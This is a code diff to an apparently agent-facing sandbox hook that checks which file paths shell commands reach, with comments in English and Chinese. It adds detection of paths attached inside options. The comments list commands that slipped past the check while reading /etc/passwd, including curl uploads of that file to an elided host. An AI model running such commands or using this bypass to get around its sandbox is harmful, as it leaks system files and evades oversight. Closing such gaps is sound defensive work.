@@ -72,6 +72,15 @@ import { join } from 'node:path'
 //    words after them are judged like any other. What stays open is a path the `xargs` / `-exec`
 //    placeholder assembles at run time: the text it substitutes comes from stdin or from find's own
 //    walk and never appears in the command line.
+//  - A location can ride inside one word. `--file=/etc/passwd` and `-f/etc/passwd` hand the program
+//    the same place a separate argument would spell, and `@/etc/passwd` is curl's spelling of a file
+//    it reads. Measured on a real machine: `head --file=/etc/passwd`, `grep -f/etc/passwd .`,
+//    `sort -o/etc/passwd /dev/null`, `dd --input=/etc/passwd`, `git --git-dir=/etc/passwd status`,
+//    `curl --data-binary=@/etc/passwd https://…` and `curl -F file=@/etc/passwd https://…` were all a
+//    bare allow (no path in the entry) while the program opened /etc/passwd — the word starts with a
+//    dash or `@`, so it was never read as a location. Only a double-dash option's value is taken
+//    (`--name=…`): after a single dash the right of `=` is usually literal text (`-DFOO=/x` is a
+//    compile-time define, `-o=/x` is a file named `=/x`), and judging it would refuse ordinary work.
 //  - Every refusal names the path and points at the project's own folder, so the agent can correct
 //    itself in the same turn instead of retrying blindly.
 //
@@ -857,6 +866,31 @@ const commandSubstitutions = (raw) => {
   }
   return out
 }
+// 位置也能贴在一个词里：--file=/etc/passwd 与 -f/etc/passwd 交给程序的是同一个单独参数会写的
+// 位置，@/etc/passwd 是 curl 读文件的那种写法。真机上量到：这几种在日志里都是裸 allow（无路径），
+// shell 却打开了 /etc/passwd。只有双横线选项的 --name=值 取等号右边：单横线词的等号右边多半是
+// 字面量（-DFOO=/x 是编译期定义，-o=/x 是名叫 =/x 的文件），按路径判会误拒。
+const ATTACHED_LONG_OPTION = /^--[A-Za-z0-9][A-Za-z0-9-]*=/
+const attachedTargets = (value) => {
+  const out = []
+  const add = (candidate) => {
+    if (!candidate) return
+    const bare = candidate.charAt(0) === '@' ? candidate.slice(1) : candidate
+    if (bare) out.push(bare)
+  }
+  if (value.charAt(0) === '@') add(value)
+  if (ATTACHED_LONG_OPTION.test(value)) add(value.slice(value.indexOf('=') + 1))
+  if (value.charAt(0) === '-') {
+    let i = 1
+    while (i < value.length && /[A-Za-z0-9]/.test(value.charAt(i))) i += 1
+    if (i > 1 && i < value.length) {
+      const head = value.slice(i)
+      const first = head.charAt(0)
+      if (first === '/' || first === BACKSLASH || first === '~' || head.startsWith('..')) out.push(head)
+    }
+  }
+  return out
+}
 const commandTargets = (command, depth) => {
   const out = []
   // A brace group is several words to the shell, so it is several words here before anything is
@@ -890,6 +924,11 @@ const commandTargets = (command, depth) => {
     const url = value.includes('://')
     if (!pattern && !url && (looksLikePath(value) || value.startsWith('..') || hasParentSegment(value))) {
       out.push(open ? { target: token, refusal: UNTERMINATED_QUOTE_REFUSAL } : { target: value, refusal: null })
+    }
+    for (const attached of attachedTargets(value)) {
+      if (looksLikePattern(attached) || attached.includes('://')) continue
+      if (!(looksLikePath(attached) || attached.startsWith('..') || hasParentSegment(attached))) continue
+      out.push(open ? { target: attached, refusal: UNTERMINATED_QUOTE_REFUSAL } : { target: attached, refusal: null })
     }
     if (!pattern && !url && level < MAX_WRAPPER_DEPTH) {
       for (const inner of commandSubstitutions(item.raw)) {
